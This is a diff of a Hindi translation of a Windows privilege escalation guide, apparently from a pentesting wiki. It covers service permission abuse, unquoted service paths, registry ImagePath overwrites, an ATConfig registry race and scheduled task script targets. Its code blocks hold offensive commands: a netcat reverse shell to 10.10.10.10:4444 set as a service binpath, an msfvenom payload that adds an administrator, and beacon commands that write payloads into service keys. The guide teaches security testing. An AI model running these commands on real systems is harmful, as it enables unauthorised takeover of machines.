 
 ```bash
 sc qc <service_name>
 ```
 
-प्रत्येक service के लिए आवश्यक privilege level जाँचने हेतु _Sysinternals_ का binary **accesschk** रखना recommended है।
+हर सेवा के लिए आवश्यक विशेषाधिकार स्तर की जाँच करने हेतु _Sysinternals_ से बाइनरी **accesschk** रखने की अनुशंसा की जाती है।
 
 ```bash
 accesschk.exe -ucqv <Service_Name> #Check rights for different groups
 ```
 
-यह जाँचने की सलाह दी जाती है कि क्या "Authenticated Users" किसी service में बदलाव कर सकते हैं:
+यह जाँचने की अनुशंसा की जाती है कि क्या "Authenticated Users" किसी सेवा में संशोधन कर सकते हैं:
 
 ```bash
 accesschk.exe -uwcqv "Authenticated Users" * /accepteula
@@ -759,14 +760,14 @@ accesschk.exe -uwcqv "BUILTIN\Users" * /accepteula 2>nul
 accesschk.exe -uwcqv "Todos" * /accepteula ::Spanish version
 ```
 
-[आप XP के लिए accesschk.exe यहाँ से डाउनलोड कर सकते हैं](https://github.com/ankh2054/windows-pentest/raw/master/Privelege/accesschk-2003-xp.exe)
+[आप यहाँ से XP के लिए accesschk.exe डाउनलोड कर सकते हैं](https://github.com/ankh2054/windows-pentest/raw/master/Privelege/accesschk-2003-xp.exe)
 
-### Service सक्षम करें
+### <span class="translation-source-anchor" id="enable-service"></span>सेवा सक्षम करें
 
-यदि आपको यह त्रुटि मिल रही है (उदाहरण के लिए SSDPSRV के साथ):
+यदि आपको यह त्रुटि आ रही है (उदाहरण के लिए SSDPSRV के साथ):
 
-_System error 1058 has occurred._\
-_सेवा शुरू नहीं की जा सकती, क्योंकि यह अक्षम है या इससे कोई सक्षम डिवाइस संबद्ध नहीं है।_
+_सिस्टम त्रुटि 1058 हुई है।_\
+_सेवा शुरू नहीं की जा सकती, क्योंकि यह या तो अक्षम है या इससे जुड़े कोई सक्षम डिवाइस नहीं हैं।_
 
 आप इसे इस तरह सक्षम कर सकते हैं
 
@@ -775,17 +776,17 @@ sc config SSDPSRV start= demand
 sc config SSDPSRV obj= ".\LocalSystem" password= ""
 ```
 
-**ध्यान रखें कि (XP SP1 के लिए) upnphost service को काम करने के लिए SSDPSRV पर निर्भर रहना पड़ता है।**
+**ध्यान दें कि (XP SP1 के लिए) upnphost सेवा काम करने के लिए SSDPSRV पर निर्भर करती है**
 
-**इस समस्या का एक अन्य समाधान** यह चलाना है:
+इस समस्या का **एक अन्य वैकल्पिक उपाय** यह चलाना है:
 
 ```
 sc.exe config usosvc start= auto
 ```
 
-### **Service binary path में बदलाव**
+### <span class="translation-source-anchor" id="modify-service-binary-path"></span>**सेवा बाइनरी का पथ संशोधित करें**
 
-ऐसी स्थिति में, जहाँ "Authenticated users" समूह के पास किसी service पर **SERVICE_ALL_ACCESS** हो, service की executable binary में बदलाव करना संभव है। **sc** को modify और execute करने के लिए:
+ऐसी स्थिति में जहाँ "Authenticated users" समूह के पास किसी सेवा पर **SERVICE_ALL_ACCESS** हो, सेवा की निष्पादन योग्य बाइनरी में संशोधन करना संभव है। संशोधन करने और निष्पादित करने के लिए **sc**:
 
 ```bash
 sc config <Service_Name> binpath= "C:\nc.exe -nv 127.0.0.1 9988 -e C:\WINDOWS\System32\cmd.exe"
@@ -795,29 +796,29 @@ sc config <Service_Name> binpath= "cmd \c C:\Users\nc.exe 10.10.10.10 4444 -e cm
 sc config SSDPSRV binpath= "C:\Documents and Settings\PEPE\meter443.exe"
 ```
 
-### सेवा पुनः प्रारंभ करें
+### <span class="translation-source-anchor" id="restart-service"></span>सेवा पुनः आरंभ करें
 
 ```bash
 wmic service NAMEOFSERVICE call startservice
 net stop [service name] && net start [service name]
 ```
 
-विभिन्न permissions के ज़रिए privileges बढ़ाए जा सकते हैं:
+विभिन्न अनुमतियों के ज़रिए विशेषाधिकार बढ़ाए जा सकते हैं:
 
-- **SERVICE_CHANGE_CONFIG**: Service binary को फिर से configure करने की अनुमति देता है।
-- **WRITE_DAC**: Permissions को फिर से configure करने की सुविधा देता है, जिससे service configurations बदलना संभव हो जाता है।
-- **WRITE_OWNER**: Ownership हासिल करने और permissions को फिर से configure करने की अनुमति देता है।
-- **GENERIC_WRITE**: Service configurations बदलने की क्षमता भी देता है।
-- **GENERIC_ALL**: यह भी service configurations बदलने की क्षमता देता है।
+- **SERVICE_CHANGE_CONFIG**: सेवा बाइनरी को फिर से कॉन्फ़िगर करने की अनुमति देता है।
+- **WRITE_DAC**: अनुमतियों को फिर से कॉन्फ़िगर करने की क्षमता देता है, जिससे सेवा कॉन्फ़िगरेशन बदलना संभव होता है।
+- **WRITE_OWNER**: स्वामित्व प्राप्त करने और अनुमतियों को पुनः कॉन्फ़िगर करने की अनुमति देता है।
+- **GENERIC_WRITE**: सेवा कॉन्फ़िगरेशन बदलने की क्षमता विरासत में मिलती है।
+- **GENERIC_ALL**: सेवा कॉन्फ़िगरेशन बदलने की क्षमता भी विरासत में मिलती है।
 
-इस vulnerability का पता लगाने और इसका फायदा उठाने के लिए _exploit/windows/local/service_permissions_ का उपयोग किया जा सकता है।
+इस भेद्यता का पता लगाने और उसका दुरुपयोग करने के लिए _exploit/windows/local/service_permissions_ का उपयोग किया जा सकता है।
 
-### Services binaries की कमजोर permissions
+### <span class="translation-source-anchor" id="services-binaries-weak-permissions"></span>सेवा बाइनरी की कमज़ोर अनुमतियाँ
 
-यदि कोई service **`LocalSystem`**, **`LocalService`**, **`NetworkService`**, या किसी privileged domain account के रूप में चलती है, लेकिन **कम privileges वाले users service EXE या उसके parent folder को modify कर सकते हैं**, तो अक्सर **binary को बदलकर और service को restart करके** उस service को hijack किया जा सकता है।
+यदि कोई सेवा **`LocalSystem`**, **`LocalService`**, **`NetworkService`** या किसी विशेषाधिकार-प्राप्त डोमेन खाते के रूप में चलती है, लेकिन **कम विशेषाधिकार वाले उपयोगकर्ता सेवा EXE या उसके पैरेंट फ़ोल्डर में बदलाव कर सकते हैं**, तो अक्सर **बाइनरी को बदलकर और सेवा को रीस्टार्ट करके** सेवा पर नियंत्रण पाया जा सकता है।
 
-**जाँचें कि क्या आप किसी service द्वारा execute की जाने वाली binary को modify कर सकते हैं**, या क्या उस **folder पर आपके पास write permissions हैं** जिसमें binary मौजूद है ([**DLL Hijacking**](dll-hijacking/index.html))**.**\
-आप **wmic** (system32 में नहीं) का उपयोग करके service द्वारा execute की जाने वाली हर binary प्राप्त कर सकते हैं और **icacls** से अपनी permissions जाँच सकते हैं:
+**जाँचें कि क्या आप सेवा द्वारा चलाए जाने वाले बाइनरी में बदलाव कर सकते हैं** या उस फ़ोल्डर पर **लिखने की अनुमति रखते हैं** जहाँ बाइनरी मौजूद है ([**DLL Hijacking**](dll-hijacking/index.html))**।**\
+आप **wmic** (system32 में नहीं) का उपयोग करके सेवा द्वारा चलाए जाने वाले सभी बाइनरी की जानकारी प्राप्त कर सकते हैं और **icacls** से अपनी अनुमतियाँ जाँच सकते हैं:
 
 ```bash
 for /f "tokens=2 delims='='" %a in ('wmic service list full^|find /i "pathname"^|find /i /v "system32"') do @echo %a >> %temp%\perm.txt
@@ -836,14 +837,14 @@ FOR /F "tokens=2 delims= " %i in (C:\Temp\Servicenames.txt) DO @echo %i >> C:\Te
 FOR /F %i in (C:\Temp\services.txt) DO @sc qc %i | findstr "BINARY_PATH_NAME" >> C:\Temp\path.txt
 ```
 
-**`Everyone`**, **`BUILTIN\Users`** या **`Authenticated Users`** को दिए गए खतरनाक ACLs खोजें—खासकर service executable पर या उसे रखने वाली directory पर **`(F)`**, **`(M)`** या **`(W)`** permissions। इसका व्यावहारिक दुरुपयोग इस तरह किया जा सकता है:<sup>[[27]](#references)</sup>
+**`Everyone`**, **`BUILTIN\Users`** या **`Authenticated Users`** को दी गई ख़तरनाक ACL अनुमतियाँ देखें, ख़ासकर **`(F)`**, **`(M)`**, या सेवा निष्पादन योग्य फ़ाइल पर अथवा उसे रखने वाली डायरेक्टरी पर **`(W)`** की अनुमति देखें। दुरुपयोग का एक व्यावहारिक तरीका:<sup>[[27]](#references)</sup>
 
-1. `sc qc <service_name>` से service account और executable path की पुष्टि करें।
-2. `icacls <path>` से पुष्टि करें कि binary में लिखने की अनुमति है।
-3. Service binary को payload या किसी वैध malicious service binary से बदलें।
-4. `sc stop <service_name> && sc start <service_name>` से service को restart करें (या reboot / service trigger का इंतज़ार करें)।
+1. `sc qc <service_name>` से सेवा खाते और निष्पादन योग्य फ़ाइल के पथ की पुष्टि करें।
+2. `icacls <path>` से पुष्टि करें कि बाइनरी में लिखा जा सकता है।
+3. सेवा बाइनरी को पेलोड या किसी मान्य दुर्भावनापूर्ण सेवा बाइनरी से बदलें।
+4. `sc stop <service_name> && sc start <service_name>` से सेवा रीस्टार्ट करें (या रीबूट/सेवा ट्रिगर होने की प्रतीक्षा करें)।
 
-उपयोगी automated checks:<sup>[[28]](#references)</sup>
+उपयोगी स्वचालित जाँचें:<sup>[[28]](#references)</sup>
 
 ```powershell
 . .\PowerUp.ps1
@@ -854,12 +855,12 @@ SharpUp.exe audit ModifiableServiceBinaries
 Invoke-PrivescCheck -Extended -Audit
 ```
 
-> अगर service किसी सामान्य user को इसे restart करने की अनुमति नहीं देती है, तो जाँचें कि क्या यह boot पर अपने-आप start होती है, इसमें ऐसा failure action है जो इसे फिर से launch करता है, या इसका उपयोग करने वाले application के ज़रिए इसे अप्रत्यक्ष रूप से trigger किया जा सकता है।
+> यदि सेवा सामान्य उपयोगकर्ता को इसे रीस्टार्ट करने की अनुमति नहीं देती है, तो जाँचें कि क्या यह बूट पर अपने-आप शुरू होती है, इसमें ऐसी विफलता कार्रवाई है जो इसे फिर से शुरू करती है, या इसका उपयोग करने वाले एप्लिकेशन से इसे अप्रत्यक्ष रूप से ट्रिगर किया जा सकता है।
 
-### Services registry modify permissions
+### <span class="translation-source-anchor" id="services-registry-modify-permissions"></span>सेवा रजिस्ट्री में बदलाव की अनुमतियाँ
 
-आपको जाँचना चाहिए कि क्या आप किसी service registry को modify कर सकते हैं।\
-आप किसी service **registry** पर अपनी **permissions** इस तरह **check** कर सकते हैं:
+आपको जाँचना चाहिए कि क्या आप किसी सेवा रजिस्ट्री में बदलाव कर सकते हैं।\
+आप इस तरह किसी सेवा **रजिस्ट्री** पर अपनी **अनुमतियाँ** **जाँच** सकते हैं:
 
 ```bash
 reg query hklm\System\CurrentControlSet\Services /s /v imagepath #Get the binary paths of the services
@@ -870,43 +871,43 @@ for /f %a in ('reg query hklm\system\currentcontrolset\services') do del %temp%\
 get-acl HKLM:\System\CurrentControlSet\services\* | Format-List * | findstr /i "<Username> Users Path Everyone"
 ```
 
-मूल permission test इस प्रकार बताया गया था:
+मूल अनुमति परीक्षण इस प्रकार बताया गया था:
 
-जाँचें कि **Authenticated Users** या **NT AUTHORITY\INTERACTIVE** के पास `FullControl` permissions हैं या नहीं। यदि हैं, तो service द्वारा execute किए जाने वाले binary को बदला जा सकता है।
+जाँचें कि क्या **Authenticated Users** या **NT AUTHORITY\INTERACTIVE** के पास `FullControl` अनुमतियाँ हैं। यदि ऐसा है, तो सेवा द्वारा चलाए जाने वाले बाइनरी में बदलाव किया जा सकता है।
 
-जाँचें कि किसी विशेष service key पर **Authenticated Users** या **NT AUTHORITY\INTERACTIVE** के पास write-capable registry permissions हैं या नहीं। केवल ACL entry होने से effective access साबित नहीं होता: deny entries, current token और inherited permissions भी मायने रखते हैं। Registry-key rights, service object के `SERVICE_CHANGE_CONFIG` और `SERVICE_START` rights से अलग होते हैं। Escalation के लिए एक उपयोगी service configuration field, service को trigger करने का तरीका और अधिक privileged service identity भी आवश्यक हैं। Microsoft के [registry-key rights](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-key-security-and-access-rights) और [service access-rights reference](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) देखें।
+जाँचें कि **Authenticated Users** या **NT AUTHORITY\INTERACTIVE** के पास किसी विशेष सेवा कुंजी पर लिखने योग्य रजिस्ट्री अनुमतियाँ हैं या नहीं। केवल ACL प्रविष्टि से प्रभावी पहुँच सिद्ध नहीं होती: अस्वीकृति प्रविष्टियाँ, मौजूदा टोकन और विरासत में मिली अनुमतियाँ मायने रखती हैं। रजिस्ट्री-कुंजी के अधिकार, सेवा ऑब्जेक्ट के `SERVICE_CHANGE_CONFIG` और `SERVICE_START` अधिकारों से अलग होते हैं। विशेषाधिकार बढ़ाने के लिए सेवा कॉन्फ़िगरेशन का उपयोगी फ़ील्ड, सेवा को ट्रिगर करने का तरीका और अधिक विशेषाधिकार वाली सेवा पहचान भी आवश्यक है। Microsoft के [रजिस्ट्री-कुंजी अधिकारों](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-key-security-and-access-rights) और [सेवा पहुँच-अधिकार संदर्भ](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) देखें।
 
-Execute किए जाने वाले binary का Path बदलने के लिए:
+निष्पादित बाइनरी का पथ बदलने के लिए:
 
 ```bash
 reg add HKLM\SYSTEM\CurrentControlSet\services\<service_name> /v ImagePath /t REG_EXPAND_SZ /d C:\path\new\binary /f
 ```
 
-### Registry symlink race से किसी भी HKLM value में write (ATConfig)
+### <span class="translation-source-anchor" id="registry-symlink-race-to-arbitrary-hklm-value-write-atconfig"></span>रजिस्ट्री सिमलिंक रेस से मनमाने HKLM मान में लेखन (ATConfig)
 
-Windows की कुछ Accessibility सुविधाएँ प्रति-यूज़र **ATConfig** keys बनाती हैं, जिन्हें बाद में एक **SYSTEM** process कॉपी करके HKLM session key में डालता है। Registry की **symbolic link race** इस privileged write को **किसी भी HKLM path** पर redirect कर सकती है, जिससे मनचाही HKLM **value write** की क्षमता मिलती है।<sup>[[18]](#references)</sup>
+Windows की कुछ सुगम्यता सुविधाएँ प्रति-उपयोगकर्ता **ATConfig** कुंजियाँ बनाती हैं, जिन्हें बाद में एक **SYSTEM** प्रक्रिया HKLM सत्र कुंजी में कॉपी करती है। रजिस्ट्री **सिम्बॉलिक लिंक रेस** उस विशेषाधिकार-प्राप्त लेखन को **किसी भी HKLM पथ** पर पुनर्निर्देशित कर सकती है, जिससे मनमाने HKLM **मान में लिखने** की क्षमता मिलती है।<sup>[[18]](#references)</sup>
 
-मुख्य locations (उदाहरण: On-Screen Keyboard `osk`):
+कुंजी के स्थान (उदाहरण: ऑन-स्क्रीन कीबोर्ड `osk`):
 
-- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATs` में installed accessibility features की सूची होती है।
-- `HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATConfig\<feature>` में यूज़र-नियंत्रित configuration रखी जाती है।
-- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\Session<session id>\ATConfig\<feature>` logon/secure-desktop transitions के दौरान बनाई जाती है और यूज़र इसमें write कर सकता है।
+- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATs` इंस्टॉल की गई सुगम्यता सुविधाओं की सूची देता है।
+- `HKCU\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\ATConfig\<feature>` उपयोगकर्ता-नियंत्रित कॉन्फ़िगरेशन संग्रहीत करता है।
+- `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Accessibility\Session<session id>\ATConfig\<feature>` लॉगऑन/सुरक्षित-डेस्कटॉप संक्रमणों के दौरान बनाया जाता है और उपयोगकर्ता इसमें लिख सकता है।
 
 दुरुपयोग का क्रम (CVE-2026-24291 / ATConfig):
 
-1. वह **HKCU ATConfig** value सेट करें जिसे SYSTEM से write करवाना है।
-2. secure-desktop copy trigger करें (जैसे, **LockWorkstation**), जिससे AT broker flow शुरू होता है।
-3. **रेस जीतें**: `C:\Program Files\Common Files\microsoft shared\ink\fsdefinitions\oskmenu.xml` पर **oplock** लगाएँ; oplock trigger होने पर **HKLM Session ATConfig** key को हटाकर उसकी जगह protected HKLM target की ओर इशारा करने वाला **registry link** बनाएँ।
-4. SYSTEM attacker द्वारा चुनी गई value को redirected HKLM path पर write करता है।
+1. वह **HKCU ATConfig** मान भरें जिसे आप SYSTEM से लिखवाना चाहते हैं।
+2. सुरक्षित-डेस्कटॉप कॉपी को ट्रिगर करें (उदा., **LockWorkstation**), जिससे AT ब्रोकर प्रक्रिया शुरू होती है।
+3. **रेस जीतने** के लिए `C:\Program Files\Common Files\microsoft shared\ink\fsdefinitions\oskmenu.xml` पर **oplock** लगाएँ; oplock सक्रिय होने पर **HKLM Session ATConfig** कुंजी को किसी संरक्षित HKLM लक्ष्य की ओर निर्देशित **रजिस्ट्री लिंक** से बदलें।
+4. SYSTEM पुनर्निर्देशित HKLM पथ पर हमलावर द्वारा चुना गया मान लिखता है।
 
-मनचाही HKLM value write की क्षमता मिलने के बाद, service configuration values overwrite करके LPE करें:
+मनमाने HKLM मान में लिखने की क्षमता मिलने के बाद, सेवा कॉन्फ़िगरेशन मानों को अधिलेखित करके LPE की ओर बढ़ें:
 
-- `HKLM\SYSTEM\CurrentControlSet\Services\<svc>\ImagePath` (EXE/command line)
+- `HKLM\SYSTEM\CurrentControlSet\Services\<svc>\ImagePath` (EXE/कमांड लाइन)
 - `HKLM\SYSTEM\CurrentControlSet\Services\<svc>\Parameters\ServiceDll` (DLL)
 
-ऐसी service चुनें जिसे सामान्य यूज़र start कर सके (जैसे, **`msiserver`**) और write के बाद उसे trigger करें। **ध्यान दें:** public exploit implementation इस race के हिस्से के रूप में workstation को **lock** करता है।
+ऐसी सेवा चुनें जिसे सामान्य उपयोगकर्ता शुरू कर सके (उदा., **`msiserver`**) और लिखने के बाद उसे ट्रिगर करें। **ध्यान दें:** सार्वजनिक एक्सप्लॉइट कार्यान्वयन रेस के हिस्से के रूप में **वर्कस्टेशन लॉक करता है**।
 
-उदाहरण के tooling (RegPwn BOF / standalone):<sup>[[19]](#references)</sup>
+उदाहरण टूलिंग (RegPwn BOF / स्टैंडअलोन):<sup>[[19]](#references)</sup>
 
 ```bash
 beacon> regpwn C:\payload.exe SYSTEM\CurrentControlSet\Services\msiserver ImagePath
@@ -914,19 +915,20 @@ beacon> regpwn C:\evil.dll SYSTEM\CurrentControlSet\Services\SomeService\Paramet
 net start msiserver
 ```
 
-### Services registry AppendData/AddSubdirectory permissions
+### <span class="translation-source-anchor" id="services-registry-appenddataaddsubdirectory-permissions"></span>Services रजिस्ट्री में AppendData/AddSubdirectory अनुमतियाँ
 
-यदि आपके पास किसी registry पर यह permission है, तो इसका मतलब है कि **आप इससे sub registries बना सकते हैं**। Windows services के मामले में, **मनमाना code execute करने के लिए यह पर्याप्त है:**
+यदि आपके पास किसी रजिस्ट्री पर यह अनुमति है, तो इसका अर्थ है कि **आप इससे उप-रजिस्ट्री बना सकते हैं**। Windows सेवाओं के मामले में, यह **मनमाना कोड निष्पादित करने के लिए पर्याप्त है:**
+
 
 {{#ref}}
 appenddata-addsubdirectory-permission-over-service-registry.md
 {{#endref}}
 
-### Unquoted Service Paths
+### <span class="translation-source-anchor" id="unquoted-service-paths"></span>बिना उद्धरण चिह्नों वाले सेवा पथ
 
-यदि executable का path quotes के अंदर नहीं है, तो Windows space से पहले खत्म होने वाले हर path को execute करने की कोशिश करेगा।
+यदि किसी निष्पादन योग्य फ़ाइल का पथ उद्धरण चिह्नों के भीतर नहीं है, तो Windows रिक्त स्थान से पहले आने वाले हर संभावित अंतिम हिस्से को निष्पादित करने की कोशिश करेगा।
 
-उदाहरण के लिए, path _C:\Program Files\Some Folder\Service.exe_ के लिए Windows इन्हें execute करने की कोशिश करेगा:
+उदाहरण के लिए, पथ `C:\Program Files\Some Folder\Service.exe` के लिए, Windows इन्हें निष्पादित करने की कोशिश करेगा:
 
 ```bash
 C:\Program.exe
@@ -934,7 +936,7 @@ C:\Program Files\Some.exe
 C:\Program Files\Some Folder\Service.exe
 ```
 
-सभी unquoted service paths सूचीबद्ध करें, built-in Windows services से जुड़े paths को छोड़कर:
+अंतर्निहित Windows सेवाओं से संबंधित पथों को छोड़कर, सभी बिना उद्धरण चिह्नों वाले सेवा पथों की सूची बनाएँ:
 
 ```bash
 wmic service get name,pathname,displayname,startmode | findstr /i auto | findstr /i /v "C:\Windows" | findstr /i /v '\"'
@@ -956,35 +958,35 @@ for /f "tokens=2" %%n in ('sc query state^= all^| findstr SERVICE_NAME') do (
 gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode | Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows*" -and $_.PathName -notlike '"*'} | select PathName,DisplayName,Name
 ```
 
-**आप metasploit से इस vulnerability का पता लगा सकते हैं और इसका exploit कर सकते हैं:** `exploit/windows/local/trusted\_service\_path` आप metasploit से मैन्युअल रूप से service binary बना सकते हैं:
+आप इस कमज़ोरी का **पता लगा सकते हैं और इसका फ़ायदा उठा सकते हैं**। इसके लिए metasploit का उपयोग करें: `exploit/windows/local/trusted\_service\_path` आप metasploit से सेवा बाइनरी मैन्युअल रूप से बना सकते हैं:
 
 ```bash
 msfvenom -p windows/exec CMD="net localgroup administrators username /add" -f exe-service -o service.exe
 ```
 
-### Recovery Actions
+### <span class="translation-source-anchor" id="recovery-actions"></span>पुनर्प्राप्ति कार्रवाइयाँ
 
-Windows उपयोगकर्ताओं को service fail होने पर की जाने वाली कार्रवाइयाँ निर्दिष्ट करने देता है। इस feature को किसी binary को point करने के लिए configure किया जा सकता है। यदि इस binary को replace किया जा सकता है, तो privilege escalation संभव हो सकता है। अधिक जानकारी [आधिकारिक documentation](<https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc753662(v=ws.11)?redirectedfrom=MSDN>) में मिल सकती है।
+Windows उपयोगकर्ताओं को यह निर्दिष्ट करने की सुविधा देता है कि कोई सेवा विफल होने पर कौन-सी कार्रवाइयाँ की जाएँ। इस सुविधा को किसी बाइनरी फ़ाइल की ओर इंगित करने के लिए कॉन्फ़िगर किया जा सकता है। यदि इस बाइनरी फ़ाइल को बदला जा सकता है, तो विशेषाधिकारों का उन्नयन संभव हो सकता है। ज़्यादा जानकारी [आधिकारिक दस्तावेज़](<https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc753662(v=ws.11)?redirectedfrom=MSDN>) में मिल सकती है।
 
-## Scheduled task script targets
+## <span class="translation-source-anchor" id="scheduled-task-script-targets"></span>शेड्यूल किए गए कार्य की स्क्रिप्ट के लक्ष्य
 
-ऐसे enabled task के लिए जो `.bat` या `.cmd` file के साथ `cmd.exe /c` चलाता है, **action arguments** में नामित script के साथ `cmd.exe` को भी जाँचें। यही बात interpreter के explicit file argument, जैसे PowerShell `-File`, पर भी लागू होती है। यदि किसी scheduled batch file में literal PowerShell `-File` call है, तो उस referenced script का ACL भी जाँचें; variables, conditionals और shell chaining के लिए manual tracing आवश्यक है। Caller द्वारा writable script या parent directory, cross-account execution का lead तभी है जब configured task principal caller से अलग हो और task वास्तव में उस action तक पहुँचे। Scripts के लिए append-only ACL मायने रख सकता है, लेकिन पहले का `exit` या अन्य control flow जोड़ी गई lines को unreachable बना सकता है। Escalation का दावा करने से पहले effective ACLs, [task execution context](https://learn.microsoft.com/en-us/windows/win32/taskschd/security-contexts-for-running-tasks), working directory, trigger और application-control policy की पुष्टि करें। Inventory के दौरान script में बदलाव न करें या task शुरू न करें।
+यदि कोई सक्षम कार्य `cmd.exe /c` को `.bat` या `.cmd` फ़ाइल के साथ चलाता है, तो **कार्रवाई के तर्कों** में नामित स्क्रिप्ट के साथ-साथ `cmd.exe` की भी जाँच करें। यही बात किसी इंटरप्रेटर के स्पष्ट फ़ाइल तर्क पर भी लागू होती है, जैसे PowerShell का `-File`। यदि किसी शेड्यूल की गई बैच फ़ाइल में PowerShell का शाब्दिक `-File` कॉल है, तो संदर्भित स्क्रिप्ट की ACL भी जाँचें; वैरिएबल, शर्तें और शेल कमांड की श्रृंखला को मैन्युअल रूप से ट्रेस करना होगा। कॉलर द्वारा लिखी जा सकने वाली स्क्रिप्ट या पैरेंट डायरेक्टरी, अलग-अलग खातों के बीच निष्पादन का संभावित रास्ता तभी है, जब कॉन्फ़िगर किया गया कार्य प्रिंसिपल कॉलर से अलग हो और कार्य वास्तव में उस कार्रवाई तक पहुँचे। केवल जोड़ने की अनुमति वाली ACL स्क्रिप्टों के लिए मायने रख सकती है, लेकिन पहले का `exit` या अन्य कंट्रोल फ़्लो जोड़ी गई पंक्तियों को पहुँच से बाहर कर सकता है। विशेषाधिकारों के उन्नयन का दावा करने से पहले प्रभावी ACL, [कार्य का निष्पादन संदर्भ](https://learn.microsoft.com/en-us/windows/win32/taskschd/security-contexts-for-running-tasks), कार्यशील डायरेक्टरी, ट्रिगर और एप्लिकेशन-कंट्रोल नीति की पुष्टि करें। इन्वेंटरी के दौरान स्क्रिप्ट में बदलाव न करें या कार्य शुरू न करें।
 
-## Accessible files पर named streams
+## <span class="translation-source-anchor" id="named-streams-on-accessible-files"></span>सुलभ फ़ाइलों में नामित स्ट्रीम
 
-NTFS पर किसी readable file में named `:$DATA` stream हो सकता है, जिसका content सामान्य directory listing में नहीं दिखता। कुछ छोटी और प्रासंगिक accessible backup या configuration files के लिए, कोई भी content खोलने से पहले stream के **नाम और आकार** देखें; Windows इन्हें [`FindFirstStreamW` / `FindNextStreamW`](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams) और PowerShell के [`Get-Item -Stream *`](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.management/get-item) के ज़रिए दिखाता है। किसी secret का संकेत देने वाला stream name केवल एक lead है। File का effective read access, filesystem का stream support, stream में usable credentials की मौजूदगी और वे वास्तव में किस account से authenticate करते हैं—इन सबकी जाँच करें। सामान्य enumeration के दौरान recursive stream scans और stream contents को print करने से बचें।
+NTFS में, पढ़ी जा सकने वाली फ़ाइल में नामित `:$DATA` स्ट्रीम हो सकती है, जिसकी सामग्री सामान्य डायरेक्टरी सूची में दिखाई नहीं देती। सुलभ बैकअप या कॉन्फ़िगरेशन फ़ाइलों के छोटे, प्रासंगिक समूह के लिए, कोई भी सामग्री खोलने से पहले स्ट्रीम के **नाम और आकार** देखें; Windows इन्हें [`FindFirstStreamW` / `FindNextStreamW`](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams) के ज़रिए उपलब्ध कराता है, और PowerShell का [`Get-Item -Stream *`](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.management/get-item)। किसी गोपनीय जानकारी का संकेत देने वाला स्ट्रीम नाम केवल एक सुराग है। फ़ाइल की प्रभावी पढ़ने की अनुमति, फ़ाइल सिस्टम द्वारा स्ट्रीम के समर्थन, स्ट्रीम में उपयोगी क्रेडेंशियल होने और उन क्रेडेंशियल से वास्तव में प्रमाणित होने वाले खाते की जाँच करें। नियमित गणना के दौरान पुनरावर्ती स्ट्रीम स्कैन करने और स्ट्रीम की सामग्री प्रिंट करने से बचें।
 
-## Scheduled Windows Driver Kit helper inputs
+## <span class="translation-source-anchor" id="scheduled-windows-driver-kit-helper-inputs"></span>अनुसूचित Windows Driver Kit सहायक इनपुट
 
-वैकल्पिक Windows Driver Kit में `StandaloneRunner.exe` शामिल है, जो अपनी run directory से `command.txt`, `reboot.rsf` और project की `working\rsf.rsf` file का उपयोग कर सकता है। कोई scheduled task या service यदि इस helper को privileged account से शुरू करती है, तो इन inputs पर low-privilege write access उस account के context में command execution करा सकता है, भले ही helper executable स्वयं protected हो। पुष्टि करें कि privileged consumer मौजूद है और **दोनों** sidecar files बनाई या modified की जा सकती हैं; केवल helper मिलना पर्याप्त नहीं है।
+वैकल्पिक Windows Driver Kit में `StandaloneRunner.exe` शामिल है, जो अपनी रन डायरेक्टरी से `command.txt`, `reboot.rsf` और प्रोजेक्ट की `working\rsf.rsf` फ़ाइल का उपयोग कर सकता है। विशेषाधिकार-युक्त खाते से इस सहायक को शुरू करने वाला कोई अनुसूचित कार्य या सेवा, इन इनपुट फ़ाइलों पर कम विशेषाधिकार वाले उपयोगकर्ता की लेखन पहुँच को उस खाते के संदर्भ में कमांड निष्पादन में बदल सकती है—भले ही सहायक निष्पादन योग्य फ़ाइल स्वयं सुरक्षित हो। विशेषाधिकार-युक्त उपभोक्ता की पुष्टि करें और सुनिश्चित करें कि **दोनों** साइडकार फ़ाइलें बनाई या संशोधित की जा सकती हैं; केवल सहायक फ़ाइल मिलना पर्याप्त नहीं है।
 
-Scheduled task के लिए, उसका action [`WorkingDirectory`](https://learn.microsoft.com/en-us/windows/win32/taskschd/execaction-workingdirectory) और दोनों sidecar paths के ACLs जाँचें। यदि task working directory निर्दिष्ट नहीं करता, तो executable की directory केवल जाँचने योग्य lead है, इस बात का प्रमाण नहीं कि task अपने inputs वहीं से पढ़ता है। Project working-file की prerequisite भी पूरी होनी चाहिए। यह मानने के बजाय कि task SYSTEM के रूप में चलता है, उसके वास्तविक task principal को जाँचें।
+अनुसूचित कार्य के लिए, उसकी कार्रवाई की [`WorkingDirectory`](https://learn.microsoft.com/en-us/windows/win32/taskschd/execaction-workingdirectory) और दोनों साइडकार पथों की ACL जाँचें। यदि कार्य कोई कार्यशील डायरेक्टरी निर्दिष्ट नहीं करता है, तो निष्पादन योग्य फ़ाइल की डायरेक्टरी केवल जाँचने के लिए एक संकेत है, इस बात का प्रमाण नहीं कि कार्य अपने इनपुट कहाँ से पढ़ता है। प्रोजेक्ट की कार्यशील फ़ाइल की पूर्व-शर्त भी पूरी होनी चाहिए। यह मानने के बजाय कि कार्य SYSTEM के रूप में चलता है, वास्तविक कार्य प्रिंसिपल की जाँच करें।
 
-## Applications
+## <span class="translation-source-anchor" id="applications"></span>एप्लिकेशन
 
-### Installed Applications
+### <span class="translation-source-anchor" id="installed-applications"></span>इंस्टॉल किए गए एप्लिकेशन
